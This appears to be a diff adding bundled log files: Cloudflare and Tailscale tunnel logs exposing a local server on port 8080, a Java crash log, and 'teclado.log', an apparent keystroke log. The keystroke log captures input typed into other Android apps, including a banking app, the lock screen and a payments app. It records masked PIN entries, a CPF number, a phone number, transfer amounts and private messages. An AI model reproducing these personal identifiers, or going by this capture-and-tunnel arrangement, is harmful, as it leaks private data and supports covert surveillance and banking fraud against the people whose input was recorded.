+2026-12-14T19:14:37Z INF +-------------------------------------------------------------------------------------+
+2026-12-14T19:14:37Z INF |  COMPONENT         TARGET                     STATUS  DETAILS                       |
+2026-12-14T19:14:37Z INF |  DNS Resolution    region1.v2.argotunnel.com  PASS    DNS Resolved successfully     |
+2026-12-14T19:14:37Z INF |  DNS Resolution    region2.v2.argotunnel.com  PASS    DNS Resolved successfully     |
+2026-12-14T19:14:37Z INF |  UDP Connectivity  region1.v2.argotunnel.com  PASS    QUIC connection successful    |
+2026-12-14T19:14:37Z INF |  UDP Connectivity  region2.v2.argotunnel.com  PASS    QUIC connection successful    |
+2026-12-14T19:14:37Z INF |  TCP Connectivity  region1.v2.argotunnel.com  PASS    HTTP/2 connection successful  |
+2026-12-14T19:14:37Z INF |  TCP Connectivity  region2.v2.argotunnel.com  PASS    HTTP/2 connection successful  |
+2026-12-14T19:14:37Z INF |  Cloudflare API    api.cloudflare.com:443     PASS    API is reachable              |
+2026-12-14T19:14:37Z INF |                                                                                     |
+2026-12-14T19:14:37Z INF |  SUMMARY: Environment is healthy. cloudflared will use 'quic' as primary protocol.  |
+2026-12-14T19:14:37Z INF +-------------------------------------------------------------------------------------+
+2026-12-14T19:14:37Z INF precheck component="DNS Resolution" details="DNS Resolved successfully" run_id=a1c2f6f1-b7b8-43f2-9a0f-39c6f1e4bd1d status=pass target=region1.v2.argotunnel.com
+2026-12-14T19:14:37Z INF precheck component="DNS Resolution" details="DNS Resolved successfully" run_id=a1c2f6f1-b7b8-43f2-9a0f-39c6f1e4bd1d status=pass target=region2.v2.argotunnel.com
+2026-12-14T19:14:37Z INF precheck component="UDP Connectivity" details="QUIC connection successful" run_id=a1c2f6f1-b7b8-43f2-9a0f-39c6f1e4bd1d status=pass target=region1.v2.argotunnel.com
+2026-12-14T19:14:37Z INF precheck component="UDP Connectivity" details="QUIC connection successful" run_id=a1c2f6f1-b7b8-43f2-9a0f-39c6f1e4bd1d status=pass target=region2.v2.argotunnel.com
+2026-12-14T19:14:37Z INF precheck component="TCP Connectivity" details="HTTP/2 connection successful" run_id=a1c2f6f1-b7b8-43f2-9a0f-39c6f1e4bd1d status=pass target=region1.v2.argotunnel.com
+2026-12-14T19:14:37Z INF precheck component="TCP Connectivity" details="HTTP/2 connection successful" run_id=a1c2f6f1-b7b8-43f2-9a0f-39c6f1e4bd1d status=pass target=region2.v2.argotunnel.com
+2026-12-14T19:14:37Z INF precheck component="Cloudflare API" details="API is reachable" run_id=a1c2f6f1-b7b8-43f2-9a0f-39c6f1e4bd1d status=pass target=api.cloudflare.com:443
+2026-12-14T19:14:37Z INF precheck complete hard_fail=false run_id=a1c2f6f1-b7b8-43f2-9a0f-39c6f1e4bd1d suggested_protocol=quic
+2026-12-14T19:14:38Z INF Registered tunnel connection connIndex=0 connection=e8dfbba1-eb90-4387-967f-615e93ab4372 event=0 ip=198.41.200.193 location=gru02 protocol=quic
+2026-12-14T19:19:01Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
+2026-12-14T19:19:01Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 dest=https://hiv-bent-hosts-tony.trycloudflare.com/health?t=m4t7k2p9x6v3n8b5z1q0w7r2 event=0 ip=198.41.200.193 type=http
+
+----- cf3.log (10322 bytes) -----
+2026-12-14T19:40:21Z INF Thank you for trying Cloudflare Tunnel. Doing so, without a Cloudflare account, is a quick way to experiment and try it out. However, be aware that these account-less Tunnels have no uptime guarantee, are subject to the Cloudflare Online Services Terms of Use (https://www.cloudflare.com/website-terms/), and Cloudflare reserves the right to investigate your use of Tunnels for violations of such terms. If you intend to use Tunnels in production you should use a pre-created named tunnel by following: https://developers.cloudflare.com/cloudflare-one/connections/connect-apps
+2026-12-14T19:40:21Z INF Requesting new quick Tunnel on trycloudflare.com...
+2026-12-14T19:40:25Z INF +--------------------------------------------------------------------------------------------+
+2026-12-14T19:40:25Z INF |  Your quick Tunnel has been created! Visit it at (it may take some time to be reachable):  |
+2026-12-14T19:40:25Z INF |  https://plane-eric-cashiers-speaker.trycloudflare.com                                     |
+2026-12-14T19:40:25Z INF +--------------------------------------------------------------------------------------------+
+2026-12-14T19:40:25Z INF Cannot determine default configuration path. No file [config.yml config.yaml] in [~/.cloudflared ~/.cloudflare-warp ~/cloudflare-warp]
+2026-12-14T19:40:25Z INF Version 2026.11.1 (Checksum 341deda3db5ec498a0482254d6c38c0b7cf01a30c37bb5dd95d2216d08955e35)
+2026-12-14T19:40:25Z INF GOOS: windows, GOVersion: go1.27.4, GoArch: amd64
+2026-12-14T19:40:25Z INF Settings: map[ha-connections:1 url:http://localhost:8080]
+2026-12-14T19:40:25Z INF Generated Connector ID: 32b22d63-5516-4551-8b42-804c228b8b32
+2026-12-14T19:40:25Z INF Initial protocol quic
+2026-12-14T19:40:25Z INF cloudflared will not automatically update on Windows systems.
+2026-12-14T19:40:25Z INF ICMP proxy will use 192.168.1.8 as source for IPv4
+2026-12-14T19:40:25Z INF ICMP proxy will use fe80::fa2f:a033:ef4e:96f9 in zone Wi-Fi as source for IPv6
+2026-12-14T19:40:25Z INF cloudflared does not support loading the system root certificate pool on Windows. Please use --origin-ca-pool <PATH> to specify the path to the certificate pool
+2026-12-14T19:40:25Z INF ICMP proxy will use 192.168.1.8 as source for IPv4
+2026-12-14T19:40:25Z INF Tunnel connection curve preferences: [X25519MLKEM768 CurveID(65074) CurveP256] connIndex=0 event=0 ip=198.41.192.67
+2026-12-14T19:40:25Z INF ICMP proxy will use fe80::fa2f:a033:ef4e:96f9 in zone Wi-Fi as source for IPv6
+2026-12-14T19:40:25Z INF Starting metrics server on 127.0.0.1:20241/metrics
+2026-12-14T19:40:25Z INF +-------------------------------------------------------------------------------------+
+2026-12-14T19:40:25Z INF |                               CONNECTIVITY PRE-CHECKS                               |
+2026-12-14T19:40:25Z INF +-------------------------------------------------------------------------------------+
+2026-12-14T19:40:25Z INF |  COMPONENT         TARGET                     STATUS  DETAILS                       |
+2026-12-14T19:40:25Z INF |  DNS Resolution    region1.v2.argotunnel.com  PASS    DNS Resolved successfully     |
+2026-12-14T19:40:25Z INF |  DNS Resolution    region2.v2.argotunnel.com  PASS    DNS Resolved successfully     |
+2026-12-14T19:40:25Z INF |  UDP Connectivity  region1.v2.argotunnel.com  PASS    QUIC connection successful    |
+2026-12-14T19:40:25Z INF |  UDP Connectivity  region2.v2.argotunnel.com  PASS    QUIC connection successful    |
+2026-12-14T19:40:25Z INF |  TCP Connectivity  region1.v2.argotunnel.com  PASS    HTTP/2 connection successful  |
+2026-12-14T19:40:25Z INF |  TCP Connectivity  region2.v2.argotunnel.com  PASS    HTTP/2 connection successful  |
+2026-12-14T19:40:25Z INF |  Cloudflare API    api.cloudflare.com:443     PASS    API is reachable              |
+2026-12-14T19:40:25Z INF |                                                                                     |
+2026-12-14T19:40:25Z INF |  SUMMARY: Environment is healthy. cloudflared will use 'quic' as primary protocol.  |
+2026-12-14T19:40:25Z INF +-------------------------------------------------------------------------------------+
+2026-12-14T19:40:25Z INF precheck component="DNS Resolution" details="DNS Resolved successfully" run_id=837accc2-e82a-473f-a6af-3a4dcc55b856 status=pass target=region1.v2.argotunnel.com
+2026-12-14T19:40:25Z INF precheck component="DNS Resolution" details="DNS Resolved successfully" run_id=837accc2-e82a-473f-a6af-3a4dcc55b856 status=pass target=region2.v2.argotunnel.com
+2026-12-14T19:40:25Z INF precheck component="UDP Connectivity" details="QUIC connection successful" run_id=837accc2-e82a-473f-a6af-3a4dcc55b856 status=pass target=region1.v2.argotunnel.com
+2026-12-14T19:40:25Z INF precheck component="UDP Connectivity" details="QUIC connection successful" run_id=837accc2-e82a-473f-a6af-3a4dcc55b856 status=pass target=region2.v2.argotunnel.com
+2026-12-14T19:40:25Z INF precheck component="TCP Connectivity" details="HTTP/2 connection successful" run_id=837accc2-e82a-473f-a6af-3a4dcc55b856 status=pass target=region1.v2.argotunnel.com
+2026-12-14T19:40:25Z INF precheck component="TCP Connectivity" details="HTTP/2 connection successful" run_id=837accc2-e82a-473f-a6af-3a4dcc55b856 status=pass target=region2.v2.argotunnel.com
+2026-12-14T19:40:25Z INF precheck component="Cloudflare API" details="API is reachable" run_id=837accc2-e82a-473f-a6af-3a4dcc55b856 status=pass target=api.cloudflare.com:443
+2026-12-14T19:40:25Z INF precheck complete hard_fail=false run_id=837accc2-e82a-473f-a6af-3a4dcc55b856 suggested_protocol=quic
+2026-12-14T19:40:26Z INF Registered tunnel connection connIndex=0 connection=9bbe49a2-a5bf-4b65-8ee9-5576560ba510 event=0 ip=198.41.192.67 location=gru20 protocol=quic
+2026-12-14T19:40:32Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
+2026-12-14T19:40:32Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=m4t7k2p9x6v3n8b5z1q0w7r2 event=0 ip=198.41.192.67 type=http
+2026-12-14T19:40:37Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
+2026-12-14T19:40:37Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=m4t7k2p9x6v3n8b5z1q0w7r2 event=0 ip=198.41.192.67 type=http
+2026-12-14T19:40:42Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
+2026-12-14T19:40:42Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=m4t7k2p9x6v3n8b5z1q0w7r2 event=0 ip=198.41.192.67 type=http
+2026-12-14T19:40:47Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
+2026-12-14T19:40:47Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=m4t7k2p9x6v3n8b5z1q0w7r2 event=0 ip=198.41.192.67 type=http
+2026-12-14T19:40:52Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
+2026-12-14T19:40:52Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=m4t7k2p9x6v3n8b5z1q0w7r2 event=0 ip=198.41.192.67 type=http
+2026-12-14T19:40:57Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
+2026-12-14T19:40:57Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=m4t7k2p9x6v3n8b5z1q0w7r2 event=0 ip=198.41.192.67 type=http
+
+----- hs_err_pid17556.log (65455 bytes) -----
+0x00007ffee4f90000 - 0x00007ffee5013000 	C:\Windows\System32\fwpuclnt.dll
+0x00007ffedb5e0000 - 0x00007ffedb5e9000 	C:\Users\thave\.vscode\extensions\redhat.java-1.58.0-win32-x64\jre\25.0.4.1-win32-x86_64\bin\extnet.dll
+
+JVMTI agents:
+c:\Users\thave\.vscode\extensions\redhat.java-1.58.0-win32-x64\lombok\lombok-1.18.39-4050.jar path:c:\Users\thave\.vscode\extensions\redhat.java-1.58.0-win32-x64\jre\25.0.4.1-win32-x86_64\bin\instrument.dll, loaded, initialized, instrumentlib options:none
+
+dbghelp: loaded successfully - version: 4.0.5 - missing functions: none
+symbol engine: initialized successfully - sym options: 0x614 - pdb path: .;c:\Users\thave\.vscode\extensions\redhat.java-1.58.0-win32-x64\jre\25.0.4.1-win32-x86_64\bin;C:\Windows\SYSTEM32;C:\Windows\WinSxS\amd64_microsoft.windows.common-controls_6595b64144ccf1df_6.0.22621.3672_none_2713b9d173822955;c:\Users\thave\.vscode\extensions\redhat.java-1.58.0-win32-x64\jre\25.0.4.1-win32-x86_64\bin\server;C:\Users\thave\AppData\Roaming\Code\User\globalStorage\redhat.java\1.58.0\config_win\org.eclipse.equinox.launcher\org.eclipse.equinox.launcher.win32.win32.x86_64_1.3.200.v20260913-1737;C:\Users\thave\AppData\Local\Temp\jna-110323676
+
+VM Arguments:
+jvm_args: -Djdk.xml.maxGeneralEntitySizeLimit=0 -Djdk.xml.totalEntitySizeLimit=0 --add-modules=ALL-SYSTEM --add-opens=java.base/java.util=ALL-UNNAMED --add-opens=java.base/java.lang=ALL-UNNAMED --add-opens=java.base/sun.nio.fs=ALL-UNNAMED -Declipse.application=org.eclipse.jdt.ls.core.id1 -Dosgi.bundles.defaultStartLevel=4 -Declipse.product=org.eclipse.jdt.ls.core.product -Djava.import.generatesMetadataFilesAtProjectRoot=false -Dm2e.project.cache.size=50 -DDetectVMInstallationsJob.disabled=true -Dfile.encoding=utf8 -XX:+UseParallelGC -XX:GCTimeRatio=4 -XX:AdaptiveSizePolicyWeight=90 -Dsun.zip.disableMemoryMapping=true -Xmx2G -Xms100m -Xlog:disable -javaagent:c:\Users\thave\.vscode\extensions\redhat.java-1.58.0-win32-x64\lombok\lombok-1.18.39-4050.jar -XX:+HeapDumpOnOutOfMemoryError -XX:HeapDumpPath=c:\Users\thave\AppData\Roaming\Code\User\workspaceStorage\d3f9ec4aced8314a46e2d12d22a9f554\redhat.java -Daether.dependencyCollector.impl=bf 
+java_command: c:\Users\thave\.vscode\extensions\redhat.java-1.58.0-win32-x64\server\plugins\org.eclipse.equinox.launcher_1.8.0.v20260804-1928.jar -configuration c:\Users\thave\AppData\Roaming\Code\User\globalStorage\redhat.java\1.58.0\config_win -data c:\Users\thave\AppData\Roaming\Code\User\workspaceStorage\d3f9ec4aced8314a46e2d12d22a9f554\redhat.java\jdt_ws --pipe=\\.\pipe\lsp-7f87216e427aef6432496a89438c963a-sock
+java_class_path (initial): c:\Users\thave\.vscode\extensions\redhat.java-1.58.0-win32-x64\server\plugins\org.eclipse.equinox.launcher_1.8.0.v20260804-1928.jar
+Launcher Type: SUN_STANDARD
+
+[Global flags]
+     uint AdaptiveSizePolicyWeight                 = 90                                        {product} {command line}
+     intx CICompilerCount                          = 2                                         {product} {ergonomic}
+     uint GCTimeRatio                              = 4                                         {product} {command line}
+     bool HeapDumpOnOutOfMemoryError               = true                                   {manageable} {command line}
+    ccstr HeapDumpPath                             = c:\Users\thave\AppData\Roaming\Code\User\workspaceStorage\d3f9ec4aced8314a46e2d12d22a9f554\redhat.java         {manageable} {command line}
+   size_t InitialHeapSize                          = 104857600                                 {product} {command line}
+   size_t MaxHeapSize                              = 2147483648                                {product} {command line}
+   size_t MaxNewSize                               = 715653120                                 {product} {ergonomic}
+   size_t MinHeapDeltaBytes                        = 524288                                    {product} {ergonomic}
+   size_t MinHeapSize                              = 104857600                                 {product} {command line}
+   size_t NewSize                                  = 34603008                                  {product} {ergonomic}
+    uintx NonNMethodCodeHeapSize                   = 5832704                                {pd product} {ergonomic}
+    uintx NonProfiledCodeHeapSize                  = 122945536                              {pd product} {ergonomic}
+    uintx ProfiledCodeHeapSize                     = 122945536                              {pd product} {ergonomic}
+    uintx ReservedCodeCacheSize                    = 251723776                              {pd product} {ergonomic}
+     bool SegmentedCodeCache                       = true                                      {product} {ergonomic}
+   size_t SoftMaxHeapSize                          = 2147483648                             {manageable} {ergonomic}
+     bool UseCompressedOops                        = true                           {product lp64_product} {ergonomic}
+     bool UseLargePagesIndividualAllocation        = false                                  {pd product} {ergonomic}
+     bool UseParallelGC                            = true                                      {product} {command line}
+
+Logging:
+Log output configuration:
+ #0: stdout all=off uptime,level,tags foldmultilines=false
+ #1: stderr all=off uptime,level,tags foldmultilines=false
+
+Release file:
+JAVA_VERSION="25.0.4.1" 
+MODULES="java.base java.compiler java.datatransfer java.xml java.prefs java.desktop java.instrument java.logging java.management java.security.sasl java.naming java.rmi java.management.rmi java.net.http java.scripting java.security.jgss java.transaction.xa java.sql java.sql.rowset java.xml.crypto java.se java.smartcardio jdk.accessibility jdk.internal.jvmstat jdk.attach jdk.charsets jdk.internal.opt jdk.zipfs jdk.compiler jdk.crypto.cryptoki jdk.crypto.ec jdk.crypto.mscapi jdk.dynalink jdk.internal.ed jdk.editpad jdk.internal.vm.ci jdk.graal.compiler jdk.graal.compiler.management jdk.hotspot.agent jdk.httpserver jdk.internal.le jdk.internal.md jdk.jartool jdk.javadoc jdk.jcmd jdk.management jdk.management.agent jdk.jconsole jdk.jdeps jdk.jdwp.agent jdk.jdi jdk.jfr jdk.jshell jdk.jsobject jdk.jstatd jdk.localedata jdk.management.jfr jdk.naming.dns jdk.naming.rmi jdk.net jdk.nio.mapmode jdk.sctp jdk.security.auth jdk.security.jgss jdk.unsupported jdk.unsupported.desktop jdk.xml.dom" 
+
+Environment Variables:
+PATH=C:\Windows\system32;C:\Windows;C:\Windows\System32\Wbem;C:\Windows\System32\WindowsPowerShell\v1.0\;C:\Windows\System32\OpenSSH\;C:\Program Files\Go\bin;C:\Program Files\Git\cmd;C:\Program Files (x86)\cloudflared\;C:\Program Files\Tailscale\;C:\Program Files\GitHub CLI\;C:\Users\thave\AppData\Local\Microsoft\WindowsApps;C:\Users\thave\AppData\Local\Programs\Microsoft VS Code\bin;C:\Users\thave\AppData\Local\GitHubCopilotCLI\;C:\Users\thave\AppData\Local\Programs\Microsoft VS Code\bin\copilot-shim;C:\Users\thave\go\bin;C:\Users\thave\AppData\Local\Python\bin;C:\Users\thave\AppData\Local\Microsoft\WinGet\Packages\Google.PlatformTools_Microsoft.Winget.Source_8wekyb3d8bbwe\platform-tools;
+USERNAME=thave
+OS=Windows_NT
+PROCESSOR_IDENTIFIER=Intel64 Family 6 Model 122 Stepping 8, GenuineIntel
+TMP=C:\Users\thave\AppData\Local\Temp
+TEMP=C:\Users\thave\AppData\Local\Temp
+
+
+
+
+Compilation memory statistics disabled.
+
+Periodic native trim disabled
+
+---------------  S Y S T E M  ---------------
+
+OS:
+ Windows 11 , 64 bit Build 22621 (10.0.22621.3672)
+OS uptime: 7 days 18:31 hours
+Hyper-V role detected
+
+CPU: total 2 (initial active 2) (2 cores per cpu, 1 threads per core) family 6 model 122 stepping 8 microcode 0x18, cx8, cmov, fxsr, mmx, 3dnowpref, sse, sse2, sse3, ssse3, sse4.1, sse4.2, popcnt, tsc, tscinvbit, aes, erms, clmul, sha, clflush, clflushopt, hv, rdtscp, rdpid
+Processor Information for the first 2 processors :
+  Max Mhz: 1101, Current Mhz: 1101, Mhz Limit: 1101
+
+Memory: 4k page, system-wide physical 3918M (91M free)
+TotalPageFile size 15694M (AvailPageFile size 238M)
+current process WorkingSet (physical memory assigned to process): 13M, peak: 248M
+current process commit charge ("private bytes"): 391M, peak: 395M
+
+vm_info: OpenJDK 64-Bit Server VM (25.0.4.1+1-LTS) for windows-amd64 JRE (25.0.4.1+1-LTS), built on 2026-08-18T00:00:00Z with MS VC++ 17.12 (VS2022)
+
+END.
+
+----- teclado.log (49818 bytes) -----
+2026-12-01 18:14:33	124592	com.android.systemui/campo	= ••••
+2026-12-01 18:18:47	124592	br.com.intermedium/campo	= •
+2026-12-01 18:18:49	124592	br.com.intermedium/campo	= Fabiano
+2026-12-01 18:18:50	124592	br.com.intermedium/campo	= Fabiano.
+2026-12-01 18:18:50	124592	br.com.intermedium/campo	= Fabiano.1
+2026-12-01 18:21:37	124592	br.com.intermedium/campo	= •
+2026-12-01 18:21:37	124592	br.com.intermedium/campo	= ••••••
+2026-12-01 18:21:39	124592	br.com.intermedium/campo	= ••••••••
+2026-12-01 18:21:39	124592	br.com.intermedium/campo	= •••••••••
+2026-12-01 18:21:57	124592	br.com.intermedium/campo	= ••
+2026-12-01 18:22:00	124592	br.com.intermedium/campo	= ••••••••
+2026-12-01 18:22:06	124592	br.com.intermedium/campo	= •••••••••
+2026-12-01 18:22:06	124592	br.com.intermedium/campo	= ••
+2026-12-01 18:22:08	124592	br.com.intermedium/campo	= •
+2026-12-01 18:22:09	124592	br.com.intermedium/campo	= ••••
+2026-12-01 18:22:09	124592	br.com.intermedium/campo	= ••••••
+2026-12-01 18:22:10	124592	br.com.intermedium/campo	= ••••••••
+2026-12-01 18:22:11	124592	br.com.intermedium/campo	= •••••••••
+2026-12-01 18:22:53	124592	br.com.intermedium/campo	= 052.565.740-19
+2026-12-01 18:23:03	124592	br.com.intermedium/campo	=  0,01
+2026-12-01 18:23:04	124592	br.com.intermedium/campo	=  0,10
+2026-12-01 18:23:05	124592	br.com.intermedium/campo	=  10,00
+2026-12-01 18:23:05	124592	br.com.intermedium/campo	=  10.000,00
+2026-12-01 18:23:06	124592	br.com.intermedium/campo	=  1.000.000,00
+2026-12-01 18:23:06	124592	br.com.intermedium/campo	=  1.000.000.000,00
+2026-12-11 11:26:30	9d6466	br.com.intermedium/campo	= •
+2026-12-11 11:26:32	9d6466	br.com.intermedium/campo	= ••
+2026-12-11 11:26:33	9d6466	br.com.intermedium/campo	= •••
+2026-12-11 11:26:33	9d6466	br.com.intermedium/campo	= ••••
+2026-12-11 11:26:33	9d6466	br.com.intermedium/campo	= •••••
+2026-12-11 11:26:34	9d6466	br.com.intermedium/campo	= ••••••
+2026-12-11 11:26:34	9d6466	br.com.intermedium/campo	= •••••••
+2026-12-11 11:26:35	9d6466	br.com.intermedium/campo	= ••••••••
+2026-12-11 11:26:35	9d6466	br.com.intermedium/campo	= •••••••••
+2026-12-11 11:26:36	9d6466	br.com.intermedium/campo	= ••••••••••
+2026-12-11 11:29:23	9d6466	br.com.intermedium/campo	= (51) 99907-3105
+2026-12-11 11:29:39	9d6466	br.com.intermedium/campo	=  0,08
+2026-12-11 11:29:40	9d6466	br.com.intermedium/campo	=  0,80
+2026-12-11 11:29:41	9d6466	br.com.intermedium/campo	=  8,00
+2026-12-11 11:29:41	9d6466	br.com.intermedium/campo	=  80,00
+2026-12-11 11:29:42	9d6466	br.com.intermedium/campo	=  800,00
+2026-12-11 11:46:29	9d6466	io.cloudwalk.infinitepaydash/campo	= (51) 99907-3105
+2026-12-13 14:52:54	f84eb8	br.com.intermedium/campo	= ••••••••••
+2026-12-13 14:58:07	c2b75d	com.android.systemui/campo	= 2
+2026-12-13 14:58:07	c2b75d	com.android.systemui/campo	= 20
+2026-12-13 14:58:08	c2b75d	com.android.systemui/campo	= •01
+2026-12-13 14:58:08	c2b75d	com.android.systemui/campo	= ••13
+2026-12-13 16:43:41	f84eb8	com.android.systemui/campo	= 0
+2026-12-13 16:43:41	f84eb8	com.android.systemui/campo	= •00
+2026-12-13 16:43:42	f84eb8	com.android.systemui/campo	= ••00
+2026-12-13 16:43:43	f84eb8	com.android.systemui/campo	= ••
+2026-12-13 16:51:36	f84eb8	app.morphe.android.apps.youtube.music/campo	= V
+2026-12-13 16:51:36	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai t
+2026-12-13 16:51:36	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai toma
+2026-12-13 16:51:37	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar 
+2026-12-13 16:51:38	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar n
+2026-12-13 16:51:38	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar no 
+2026-12-13 16:51:38	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar no cu
+2026-12-13 16:51:39	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar no cu,
+2026-12-13 16:51:39	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar no cu, g
+2026-12-13 16:51:40	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar no cu, galt
+2026-12-13 16:51:41	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar no cu, falta d
+2026-12-13 16:51:41	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar no cu, falta de c
+2026-12-13 16:51:42	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar no cu, falta de cria
+2026-12-13 16:51:42	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar no cu, falta de criati
+2026-12-13 16:51:42	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar no cu, falta de criativa
+2026-12-13 16:51:43	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar no cu, falta de criativade
+2026-12-13 16:51:44	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar no cu, falta de criatividade d
+2026-12-13 16:51:44	f84eb8	app.morphe.android.apps.youtube.music/campo	= Vai tomar no cu, falta de criatividade do k
+2026-12-13 18:07:00	f84eb8	com.android.systemui/campo	= 0
+2026-12-13 18:07:00	f84eb8	com.android.systemui/campo	= •00
+2026-12-13 18:07:01	f84eb8	com.android.systemui/campo	= •••0
+2026-12-13 18:07:02	f84eb8	com.android.systemui/campo	= ••
+2026-12-15 02:13:11	00f317	com.android.systemui/campo	= 0
+2026-12-15 02:13:12	00f317	com.android.systemui/campo	= •00
+2026-12-15 02:13:12	00f317	com.android.systemui/campo	= •••0
+2026-12-15 02:13:13	00f317	com.android.systemui/campo	= ••
+2026-12-15 02:21:44	00f317	com.android.systemui/campo	= 0
+2026-12-15 02:21:45	00f317	com.android.systemui/campo	= •00
+2026-12-15 02:21:45	00f317	com.android.systemui/campo	= ••
+
+----- tunel.log (3106 bytes) -----
+[18:48:21] === tunel iniciado ===
+[18:48:31] FUNNEL ATIVO E SAUDAVEL: https://srv-01.taild5d6cf.ts.net
+[18:48:38] host publicado: srv-01.taild5d6cf.ts.net
+[01:03:34] === tunel iniciado ===
+[01:03:46] funnel nao respondeu
+[01:03:46]    
+[01:03:46]    https://srv-01.taild5d6cf.ts.net/
+[01:03:46]    |-- proxy http://127.0.0.1:8080
+[01:03:46]    
+[01:03:46]    Funnel started and running in the background.
+[01:03:46]    To disable the proxy, run: tailscale funnel --https=443 off
+[01:03:46] abrindo quick tunnel
+[01:04:38] quick tunnel nao respondeu
+[01:04:47] funnel nao respondeu
+[01:04:47]    
+[01:04:48]    https://srv-01.taild5d6cf.ts.net/
+[01:04:48]    |-- proxy http://127.0.0.1:8080
+[01:04:48]    
+[01:04:48]    Funnel started and running in the background.
+[01:04:48]    To disable the proxy, run: tailscale funnel --https=443 off
+[01:04:49] abrindo quick tunnel
+[01:05:45] quick tunnel nao respondeu
+[01:05:57] funnel nao respondeu
+[01:05:58]    
+[01:05:59]    https://srv-01.taild5d6cf.ts.net/
+[01:05:59]    |-- proxy http://127.0.0.1:8080
+[01:06:00]    
+[01:06:00]    Funnel started and running in the background.
+[01:06:00]    To disable the proxy, run: tailscale funnel --https=443 off
+[01:06:00] abrindo quick tunnel
+[01:06:51] quick tunnel nao respondeu
+[01:07:03] funnel nao respondeu
+[01:07:03]    
+[01:07:03]    https://srv-01.taild5d6cf.ts.net/
+[01:07:03]    |-- proxy http://127.0.0.1:8080
+[01:07:04]    
+[01:07:04]    Funnel started and running in the background.
+[01:07:04]    To disable the proxy, run: tailscale funnel --https=443 off
+[01:07:04] abrindo quick tunnel
+[01:07:52] quick tunnel nao respondeu
+[01:08:01] funnel nao respondeu
+[01:08:01]    
+[01:08:01]    https://srv-01.taild5d6cf.ts.net/
+[01:08:01]    |-- proxy http://127.0.0.1:8080
+[01:08:01]    
+[01:08:01]    Funnel started and running in the background.
+[01:08:01]    To disable the proxy, run: tailscale funnel --https=443 off
+[01:08:01] abrindo quick tunnel
+[01:08:59] quick tunnel nao respondeu
+[01:09:08] funnel nao respondeu
+[01:09:08]    
+[01:09:08]    https://srv-01.taild5d6cf.ts.net/
+[01:09:08]    |-- proxy http://127.0.0.1:8080
+[01:09:08]    
+[01:09:08]    Funnel started and running in the background.
